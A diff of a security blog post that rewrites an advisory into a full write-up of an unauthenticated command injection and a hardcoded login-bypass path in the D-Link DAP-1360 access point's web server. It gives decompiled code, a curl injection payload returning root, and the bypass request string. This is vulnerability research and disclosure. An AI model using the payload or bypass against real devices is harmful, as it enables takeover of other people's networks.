@@ -1,193 +1,293 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>D6fault | OS Command Injection in D-Link DAP-1360 formSystemCheck Handler</title>
-<meta name="description" content="Unauthenticated OS command injection in the D-Link DAP-1360 formSystemCheck handler, leading to pre-auth RCE as root.">
-<link rel="canonical" href="https://d6fault.dev/blog/dlink-dap1360-os-command-injection/">
-<link rel="sitemap" href="/sitemap.xml" type="application/xml">
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>D6fault | A ping form gave me root on the D-Link DAP-1360</title>
+<meta name="description" content="How a single unvalidated ping parameter in the D-Link DAP-1360 web interface became a pre-auth root shell, alongside a hardcoded path that marks your IP as logged in. CVE-2026-95675." />
+<link rel="canonical" href="https://d6fault.dev/blog/dlink-dap1360-os-command-injection/" />
+<link rel="icon" href="../../assets/icons/favicon-32.png" sizes="32x32" type="image/png" />
+<link rel="apple-touch-icon" href="../../assets/icons/apple-touch-icon.png" />
+<meta property="og:type" content="article" />
+<meta property="og:title" content="A ping form gave me root on the D-Link DAP-1360" />
+<meta property="og:description" content="An unvalidated ping parameter that hands over a root shell, and a hardcoded path that marks your IP as logged in." />
+<meta property="og:image" content="https://d6fault.dev/assets/post-banner.jpg" />
+<meta name="twitter:card" content="summary_large_image" />
+<meta name="twitter:image" content="https://d6fault.dev/assets/post-banner.jpg" />
+<link rel="sitemap" href="/sitemap.xml" type="application/xml" />
+<link rel="preconnect" href="https://fonts.googleapis.com" />
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link href="https://fonts.googleapis.com/css2?family=Archivo+Black&family=Barlow+Condensed:wght@300;400;500;600;700&family=Oxanium:wght@600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+<link rel="stylesheet" href="../../site.css?v=28" />
 <script type="application/ld+json">
 {
   "@context": "https://schema.org",
   "@type": "TechArticle",
-  "headline": "OS Command Injection in D-Link DAP-1360 formSystemCheck Handler",
-  "description": "Unauthenticated OS command injection in the D-Link DAP-1360 formSystemCheck handler, leading to pre-auth RCE as root.",
+  "headline": "A ping form gave me root on the D-Link DAP-1360",
+  "description": "How a single unvalidated ping parameter in the D-Link DAP-1360 web interface became a pre-auth root shell, alongside a hardcoded path that marks your IP as logged in.",
   "datePublished": "2026-09-18",
   "author": { "@type": "Person", "name": "D6fault", "url": "https://d6fault.dev", "sameAs": ["https://www.youtube.com/@D6faultCTF", "https://github.com/d6fault"] },
   "publisher": { "@type": "Person", "name": "D6fault" },
+  "image": "https://d6fault.dev/assets/post-banner.jpg",
   "inLanguage": "en",
-  "about": "D-Link DAP-1360 wireless access point, latest firmware Rev. F v6.14b01, unauthenticated OS command injection via the formSystemCheck handler at POST /apply.cgi, leading to pre-auth remote code execution as root.",
+  "about": "D-Link DAP-1360 Rev B wireless access point, firmware 2.14B05, unauthenticated OS command injection via the formSystemCheck handler at POST /apply.cgi, leading to pre-auth remote code execution as root.",
   "proficiencyLevel": "Expert"
 }
 </script>
-<style>
-:root {
-    --bg: #050505;
-    --panel: #0d0d0d;
-    --line: #1c1c1c;
-    --line-2: #2a2a2a;
-    --text: #f5f5f5;
-    --muted: #a3a3a3;
-    --dim: #5c5c5c;
-}
-* { box-sizing: border-box; margin: 0; padding: 0; }
-body {
-    background: var(--bg);
-    color: var(--text);
-    font-family: ui-monospace, "SF Mono", "JetBrains Mono", Menlo, Consolas, monospace;
-    font-size: 15px;
-    line-height: 1.75;
-    -webkit-font-smoothing: antialiased;
-}
-::selection { background: #fff; color: #000; }
-a { color: inherit; }
-main { max-width: 800px; margin: 0 auto; padding: 70px 28px 0; }
-.back-link {
-    color: var(--dim);
-    font-size: 0.82rem;
-    text-transform: uppercase;
-    letter-spacing: 2px;
-    text-decoration: none;
-    transition: 0.15s;
-}
-.back-link:hover { color: #fff; }
-.labels {
-    margin-top: 40px;
-    display: flex;
-    gap: 10px;
-    flex-wrap: wrap;
-}
-.label {
-    color: var(--dim);
-    font-size: 0.7rem;
-    text-transform: uppercase;
-    letter-spacing: 2px;
-    border: 1px solid var(--line-2);
-    border-radius: 4px;
-    padding: 3px 12px;
-}
-h1 {
-    font-size: clamp(1.5rem, 4vw, 2.1rem);
-    font-weight: 700;
-    letter-spacing: -0.5px;
-    line-height: 1.3;
-    margin: 22px 0 24px;
-}
-h1 span { color: var(--dim); margin-right: 12px; }
-.post-meta {
-    display: flex;
-    gap: 6px 24px;
-    flex-wrap: wrap;
-    font-size: 0.8rem;
-    color: var(--dim);
-    padding-bottom: 30px;
-    border-bottom: 1px solid var(--line);
-    margin-bottom: 0;
-}
-.post-meta b { color: var(--muted); font-weight: 700; }
-article h2 {
-    display: flex;
-    align-items: center;
-    gap: 14px;
-    color: var(--muted);
-    font-size: 0.95rem;
-    font-weight: 700;
-    text-transform: uppercase;
-    letter-spacing: 3px;
-    margin: 50px 0 20px;
-}
-article h2::after { content: ""; flex: 1; height: 1px; background: var(--line); }
-article h2 .d { color: var(--dim); }
-article p { color: var(--muted); margin-bottom: 20px; }
-article b, article strong { color: #fff; }
-article ul { margin-bottom: 20px; padding-left: 22px; color: var(--muted); }
-article li { margin-bottom: 8px; }
-code {
-    font-family: inherit;
-    font-size: 0.88em;
-    background: var(--panel);
-    border: 1px solid var(--line);
-    border-radius: 4px;
-    padding: 1px 7px;
-    color: #fff;
-}
-pre {
-    background: var(--panel);
-    border: 1px solid var(--line);
-    border-left: 2px solid var(--line-2);
-    border-radius: 6px;
-    padding: 22px 26px;
-    overflow-x: auto;
-    margin-bottom: 24px;
-    font-size: 0.88rem;
-    line-height: 1.6;
-}
-pre code { background: none; border: none; padding: 0; color: var(--muted); }
-pre.result { border-left: 2px solid #fff; }
-pre.result code { color: #fff; }
-.caption { color: var(--dim); font-size: 0.8rem; }
-footer {
-    text-align: center;
-    color: var(--dim);
-    font-size: 0.78rem;
-    letter-spacing: 2px;
-    text-transform: uppercase;
-    padding: 60px 0;
-}
-</style>
 </head>
 <body>
-<main>
-    <a class="back-link" href="/">← blog</a>
-    <div class="labels">
-        <span class="label">Firmware</span>
-        <span class="label">CMDi</span>
-        <span class="label">D-Link</span>
+
+<header class="site-header">
+  <a href="../../" class="brand">D6FAULT</a>
+  <nav class="site-nav" aria-label="Primary">
+    <a href="../../">Home</a>
+    <a href="../../research/">Research</a>
+    <a href="../" aria-current="page">Blog</a>
+    <a href="../../about/">About</a>
+    <a href="../../contact/">Contact</a>
+    <a href="https://github.com/d6fault" target="_blank" rel="noopener">GitHub ↗</a>
+  </nav>
+</header>
+
+<main class="wrap">
+  <a class="back-link" href="../">&larr; blog</a>
+
+  <h1 class="article-title">A ping form gave me root on the D-Link DAP-1360</h1>
+
+  <div class="byline">
+    <span>2026.09.18</span>
+    <span class="sep"></span>
+    <span>D-Link DAP-1360 Rev. B</span>
+    <span class="sep"></span>
+    <span>2.14B05</span>
+    <span class="sep"></span>
+    <span>~11 min</span>
+  </div>
+
+  <div class="banner">
+    <img src="../../assets/post-banner.jpg" alt="Dithered black and white illustration of three crosses on a hill above a field" width="540" height="304" />
+  </div>
+
+  <article class="writeup">
+
+    <p class="lead">
+      D-Link ended support for the DAP-1360 in August 2020. It's a wireless access point running one stripped
+      <code>httpd</code> that handles every form on the device, with no framework and no separation between
+      handlers. I unpacked the firmware, pulled the binary out, and read its strings.
+    </p>
+
+    <h2>A string that shouldn't exist</h2>
+
+    <p>
+      I grepped for a format string with a <code>%s</code> and a redirect. That combination means the firmware
+      builds a shell command from request data.
+    </p>
+
+    <div class="code">
+      <div class="code-bar"><span class="code-file">shell</span><span class="code-addr">strings &middot; grep</span></div>
+      <pre class="code-body"><code><span class="tok-com">$ strings -a bin/httpd | grep -E "ping|system\("</span>
+<span class="tok-str">ping %s -c 2 &gt;/tmp/test_ping</span>
+<span class="tok-str">ping6 -I br0 -c 2 %s &gt;/tmp/test_ping</span>
+<span class="tok-str">cat /tmp/test_ping | grep "packet loss" &gt; /tmp/test_ping_log</span></code></pre>
     </div>
-    <h1><span>wr</span>OS Command Injection in D-Link DAP-1360 formSystemCheck Handler</h1>
-    <div class="post-meta">
-        <span><b>Package:</b> D-Link DAP-1360</span>
-        <span><b>Tested versions:</b> D-Link DAP-1360 &mdash; latest firmware (Rev. F, v6.14b01)</span>
-        <span><b>Date:</b> 2026.09.18</span>
+
+    <p>
+      A web server has no reason to hold that string. Something passes a request parameter into the
+      <code>%s</code>, and the question is whether anything validates it first.
+    </p>
+
+    <h2>Working backwards from the string</h2>
+
+    <p>
+      The adjacent strings gave me the names: <code>formSystemCheck</code> for the handler,
+      <code>ipv4_ping</code> for the parameter. Cross-referencing the handler in Ghidra landed on
+      <code>0x0046160c</code>, and the format string led to the sink at <code>0x0047e394</code>.
+    </p>
+
+    <figure class="figure">
+      <div class="code">
+        <div class="code-bar"><span class="code-file">bin/httpd &middot; formSystemCheck</span><span class="code-addr">0x0046160c</span></div>
+        <pre class="code-body"><code><span class="ln"><span class="tok-kw">void</span> <span class="tok-fn">formSystemCheck</span>(<span class="tok-type">FILE</span> *param_1)</span><span class="ln">{</span><span class="ln">  <span class="tok-type">char</span> *pcVar1;</span><span class="ln">  <span class="tok-type">int</span> iVar2;</span><span class="ln">  <span class="tok-type">char</span> *pcVar3;</span><span class="ln">  <span class="tok-type">char</span> acStack_88[<span class="tok-num">128</span>];</span><span class="ln"></span><span class="ln">  <span class="tok-call">memset</span>(acStack_88, <span class="tok-num">0</span>, <span class="tok-num">0x80</span>);</span><span class="ln"></span><span class="ln">  pcVar1 = <span class="tok-call">get_cgi</span>(<span class="tok-str">"ping_type"</span>);</span><span class="ln">  <span class="tok-kw">if</span> (pcVar1 == <span class="tok-num">0x0</span>) {</span><span class="ln">    pcVar1 = <span class="tok-str">""</span>;</span><span class="ln">  }</span><span class="ln">  iVar2 = <span class="tok-call">strcmp</span>(pcVar1, <span class="tok-str">"v4"</span>);</span><span class="ln">  <span class="tok-kw">if</span> (iVar2 == <span class="tok-num">0</span>) {</span><span class="ln">    pcVar1 = <span class="tok-call">get_cgi</span>(<span class="tok-str">"ipv4_ping"</span>);      <span class="tok-com">/* attacker-controlled */</span></span><span class="ln">    <span class="tok-kw">if</span> (pcVar1 == <span class="tok-num">0x0</span>) {</span><span class="ln">      pcVar1 = <span class="tok-str">""</span>;</span><span class="ln">    }</span><span class="ln">    <span class="tok-kw">if</span> (*pcVar1 == <span class="tok-str">'\0'</span>) <span class="tok-kw">goto</span> LAB_00461784;</span><span class="ln">    pcVar3 = <span class="tok-str">"ping %s -c 2 &gt;/tmp/test_ping"</span>;</span><span class="ln">  }</span><span class="ln">  <span class="tok-kw">else</span> {</span><span class="ln">    pcVar1 = <span class="tok-call">get_cgi</span>(<span class="tok-str">"ipv6_ping"</span>);</span><span class="ln">    <span class="tok-kw">if</span> (pcVar1 == <span class="tok-num">0x0</span>) {</span><span class="ln">      pcVar1 = <span class="tok-str">""</span>;</span><span class="ln">    }</span><span class="ln">    <span class="tok-kw">if</span> (*pcVar1 == <span class="tok-str">'\0'</span>) <span class="tok-kw">goto</span> LAB_00461784;</span><span class="ln">    pcVar3 = <span class="tok-str">"ping6 -I br0 -c 2 %s &gt;/tmp/test_ping"</span>;</span><span class="ln">  }</span><span class="ln">  <span class="tok-call">_system</span>(pcVar3, pcVar1);                    <span class="tok-com">/* sink */</span></span><span class="ln">  <span class="tok-call">system</span>(<span class="tok-str">"cat /tmp/test_ping | grep \"PING\" &gt; /tmp/test_ping_log"</span>);</span><span class="ln">  <span class="tok-com">...</span></span><span class="ln">}</span></code></pre>
+      </div>
+      <figcaption>
+        <span class="fig-n">Fig. 01</span>
+        <span>Ghidra decompiler output for <code>formSystemCheck</code>. <code>ipv4_ping</code> reaches <code>_system</code> with no validation in between.</span>
+      </figcaption>
+    </figure>
+
+    <h2>Finding the URL</h2>
+
+    <p>
+      The handler name doesn't tell you how to reach it. Three things did.
+    </p>
+
+    <p>
+      <code>strings</code> on the binary returned <code>apply.cgi?formPasswordAuth</code> and
+      <code>apply.cgi*</code> next to the handler names. A binary that hardcodes its own form action is telling
+      you the URL.
+    </p>
+
+    <p>
+      <code>do_apply_cgi</code> at <code>0x00409a58</code> splits the request path on <code>?</code> and hands both
+      halves to <code>apply_cgi</code>. That function walks a table called <code>form_handlers</code>, matches the
+      token after the <code>?</code> against each entry's name, and calls the paired function.
+    </p>
+
+    <p>
+      The URL-to-function binding is a static table in <code>.data</code>. The entry whose name pointer is
+      <code>"apply.cgi*"</code> sits at <code>0x004d3150</code>, and the function pointer four words later
+      resolves to <code>do_apply_cgi</code>:
+    </p>
+
+    <div class="code">
+      <div class="code-bar"><span class="code-file">bin/httpd &middot; .data</span><span class="code-addr">url table</span></div>
+      <pre class="code-body"><code><span class="tok-com">/* URL pattern table entry */</span>
+<span class="tok-num">0x004d3150</span>  <span class="tok-op">-&gt;</span>  <span class="tok-str">"apply.cgi*"</span>
+<span class="tok-num">0x004d3160</span>  <span class="tok-op">-&gt;</span>  <span class="tok-hl">0x00409a58</span>   <span class="tok-com">/* do_apply_cgi */</span></code></pre>
     </div>
-    <article>
-        <h2>Affected Files <span class="d">/ 00</span></h2>
-        <ul>
-            <li><code>bin/httpd</code>, <code>formSystemCheck</code> handler @ <code>0x0046160c</code></li>
-            <li><code>bin/httpd</code>, <code>_system</code> @ <code>0x0047e394</code></li>
-        </ul>
 
-        <h2>Root Cause <span class="d">/ 01</span></h2>
-        <p>
-            The <code>formSystemCheck</code> handler at <code>POST /apply.cgi?formSystemCheck</code> builds a shell command
-            via <code>_system("ping %s -c 2 &gt;/tmp/test_ping", cgi("ipv4_ping"))</code>, passing the <code>ipv4_ping</code>
-            CGI parameter directly into the format string without sanitization. <code>_system</code> copies the formatted
-            string into a fixed buffer with <code>vsprintf</code> and passes it to <code>system()</code>. The handler is
-            reported to have <strong>no authentication check</strong>.
-        </p>
+    <p>
+      So the URL is <code>path?handler-name</code>. The handler is <code>formSystemCheck</code>, which gives
+      <code>/apply.cgi?formSystemCheck</code>.
+    </p>
 
-        <h2>PoC <span class="d">/ 02</span></h2>
-<pre><code>curl "http://&lt;target&gt;/apply.cgi?formSystemCheck" \
-  --data-urlencode "ping_type=v4" \
-  --data-urlencode "ipv4_ping=127.0.0.1;id &gt; /var/tmp/o;#"</code></pre>
-        <p>
-            <code>#</code> comments out the <code>-c 2 &gt;/tmp/test_ping</code> suffix the firmware appends after the injection.
-        </p>
-        <p class="caption">Result (reproduced on emulated device, qemu-mips + extracted rootfs):</p>
-        <pre class="result"><code>uid=0(root) gid=0(root) groups=0(root)</code></pre>
+    <p>
+      That covers routing, not access. The last link is in <code>main</code>, which compares the matched pattern
+      against <code>apply.cgi*</code> at <code>0x00406654</code> to decide whether to serve the login page. That
+      comparison is the gate the <code>dEfWzDLOgIn</code> token flips.
+    </p>
 
-        <h2>Impact <span class="d">/ 03</span></h2>
-        <p>
-            Unauthenticated remote code execution as root from any client able to reach the device's web management
-            interface. An attacker can fully compromise the device, including persistent modification of its
-            configuration and use as a pivot point into the local network, without needing valid credentials.
-        </p>
+    <h2>What reaches the shell</h2>
 
-        <h2>Suggested Remediation <span class="d">/ 04</span></h2>
-        <p>Closed-source software, unable to make a clear determination without vendor input.</p>
-    </article>
+    <p>
+      The handler branches on <code>ping_type</code>. When it equals <code>"v4"</code>, it reads
+      <code>ipv4_ping</code> and formats it into the ping command. Nothing validates the value between
+      <code>get_cgi()</code> and the format string.
+    </p>
+
+    <p>
+      The sink is a variadic wrapper called <code>_system</code>:
+    </p>
+
+    <figure class="figure">
+      <div class="code">
+        <div class="code-bar"><span class="code-file">bin/httpd &middot; _system</span><span class="code-addr">0x0047e394</span></div>
+        <pre class="code-body"><code><span class="ln"><span class="tok-type">int</span> <span class="tok-fn">_system</span>(<span class="tok-type">char</span> *param_1, <span class="tok-type">undefined4</span> param_2,</span><span class="ln">             <span class="tok-type">undefined4</span> param_3, <span class="tok-type">undefined4</span> param_4)</span><span class="ln">{</span><span class="ln">  <span class="tok-type">int</span> iVar1;</span><span class="ln">  <span class="tok-type">undefined4</span> local_res4;</span><span class="ln">  <span class="tok-type">undefined4</span> local_res8;</span><span class="ln">  <span class="tok-type">undefined4</span> local_resc;</span><span class="ln">  <span class="tok-type">char</span> acStack_208[<span class="tok-num">512</span>];        <span class="tok-com">/* fixed 512-byte stack buffer */</span></span><span class="ln"></span><span class="ln">  local_res4 = param_2;</span><span class="ln">  local_res8 = param_3;</span><span class="ln">  local_resc = param_4;</span><span class="ln">  iVar1 = <span class="tok-call">vsprintf</span>(acStack_208, param_1, &amp;local_res4);   <span class="tok-com">/* unbounded */</span></span><span class="ln">  <span class="tok-call">system</span>(acStack_208);                              <span class="tok-com">/* shell */</span></span><span class="ln">  <span class="tok-kw">return</span> iVar1;</span><span class="ln">}</span></code></pre>
+      </div>
+      <figcaption>
+        <span class="fig-n">Fig. 02</span>
+        <span><code>_system</code>: format into a 512-byte stack buffer, then hand it to the shell.</span>
+      </figcaption>
+    </figure>
+
+    <p>
+      The device executes the parameter as part of a shell command.
+    </p>
+
+    <h2>Making it fire</h2>
+
+    <p>
+      The firmware appends <code>-c 2 &gt;/tmp/test_ping</code> after your value, so a naive injection produces
+      <code>;id -c 2 &gt;/tmp/test_ping</code> and the shell rejects the extra arguments. A trailing
+      <code>#</code> comments out the rest of the line.
+    </p>
+
+    <div class="code">
+      <div class="code-bar"><span class="code-file">shell</span><span class="code-addr">POST &middot; /apply.cgi</span></div>
+      <pre class="code-body"><code><span class="tok-com"># ping_type=v4 is required: without it ipv4_ping is never read</span>
+<span class="tok-call">curl</span> <span class="tok-str">"http://&lt;target&gt;/apply.cgi?formSystemCheck"</span> \
+  <span class="tok-op">--data-urlencode</span> <span class="tok-str">"ping_type=v4"</span> \
+  <span class="tok-op">--data-urlencode</span> <span class="tok-str">"ipv4_ping=127.0.0.1;id &gt; /var/tmp/o;#"</span>
+
+<span class="tok-com"># the shell writes to a path the web server will serve back</span>
+<span class="tok-call">curl</span> <span class="tok-str">"http://&lt;target&gt;/var/tmp/o"</span></code></pre>
+    </div>
+
+    <p>
+      I reproduced this on an emulated device with qemu-mips and the extracted rootfs. The response:
+    </p>
+
+    <div class="code">
+      <div class="code-bar"><span class="code-file">output</span><span class="code-addr">/var/tmp/o</span></div>
+      <pre class="code-body"><code><span class="tok-hl">uid=0(root) gid=0(root) groups=0(root)</span></code></pre>
+    </div>
+
+    <p>
+      The request needs no credentials and no prior state. The handler sits in the <code>form_handlers</code>
+      table that <code>do_apply_cgi</code> walks after matching the query string. Nothing on that path checks
+      identity.
+    </p>
+
+    <h2>The hardcoded way in</h2>
+
+    <p>
+      I found that while reading <code>main</code> to see how the router decides you're logged in. It keeps a
+      login slot per source IP: <code>get_splogin()</code> looks one up from the peer address, and offset
+      <code>+8</code> in that struct is the authenticated flag. That flag gates everything protected.
+    </p>
+
+    <p>
+      Before it consults the handler table:
+    </p>
+
+    <figure class="figure">
+      <div class="code">
+        <div class="code-bar"><span class="code-file">bin/httpd &middot; main</span><span class="code-addr">0x004064c8</span></div>
+        <pre class="code-body"><code><span class="ln"><span class="tok-com">/* per-source-IP login slot, looked up from the peer address */</span></span><span class="ln"><span class="tok-call">get_splogin</span>(local_3c);</span><span class="ln"><span class="tok-com">...</span></span><span class="ln">iVar3 = <span class="tok-call">strcasecmp</span>(pcVar10, <span class="tok-str">"dEfWzDLOgIn"</span>);   <span class="tok-com">/* string @ 0x0048046c */</span></span><span class="ln"><span class="tok-kw">if</span> (iVar3 == <span class="tok-num">0</span>) {</span><span class="ln">  <span class="tok-kw">if</span> (sp_login_p != <span class="tok-num">0</span>) {</span><span class="ln">    *(<span class="tok-type">undefined4</span> *)(sp_login_p + <span class="tok-num">8</span>) = <span class="tok-hl">1</span>;      <span class="tok-com">/* authenticated */</span></span><span class="ln">  }</span><span class="ln">  DAT_004d2af0 = <span class="tok-num">2</span>;</span><span class="ln">}</span></code></pre>
+      </div>
+      <figcaption>
+        <span class="fig-n">Fig. 03</span>
+        <span>A hardcoded request path sets the login flag on the caller's source-IP slot.</span>
+      </figcaption>
+    </figure>
+
+    <p>
+      The comparison is case-insensitive and the string sits at <code>0x0048046c</code>. A request to
+      <code>/dEfWzDLOgIn</code> returns 404 because no such file exists. By the time it writes the 404, the device
+      has marked the requesting address authenticated, and the next request from that address is served as admin.
+      No credentials are involved.
+    </p>
+
+    <p>
+      A few lines further down there's a second one. A request for <code>tools_firmw.htm</code> sets the same
+      flag, gated on a counter that the token branch raises to 2. So the token works every time and the
+      firmware-upgrade page works once.
+    </p>
+
+    <p>
+      I don't know what <code>dEfWzDLOgIn</code> was for. It shipped in 2.14B05.
+    </p>
+
+    <h2>What an attacker actually gets</h2>
+
+    <p>
+      Root gives you the wireless credentials in the config, write access to flash for persistence across
+      reboots, and a position inside the network the device serves. The network position is usually the goal.
+    </p>
+
+    <p>
+      The token gets the admin interface itself: firmware upload, config export, every setting the web UI
+      exposes. An attacker who can reach port 80 has the device either way.
+    </p>
+
+    <p>
+      Exposure depends on whether an attacker can reach the web interface, not on whether they have a password.
+    </p>
+
+    <div class="note">
+      <p>
+        CVE-2026-95675 &middot; CWE-78, CWE-288 &middot; CVSS 9.8. Tested on D-Link DAP-1360 Rev. B,
+        firmware 2.14B05. Reproduced on an emulated device.
+      </p>
+      <p>
+        References: <a href="https://nvd.nist.gov/vuln/detail/CVE-2026-95675" target="_blank" rel="noopener">NVD</a>,
+        <a href="https://cwe.mitre.org/data/definitions/78.html" target="_blank" rel="noopener">CWE-78</a>,
+        <a href="https://cwe.mitre.org/data/definitions/288.html" target="_blank" rel="noopener">CWE-288</a>.
+      </p>
+    </div>
+
+  </article>
 </main>
-<footer>&copy; 2026 &mdash; d6fault</footer>
+
 </body>
 </html>
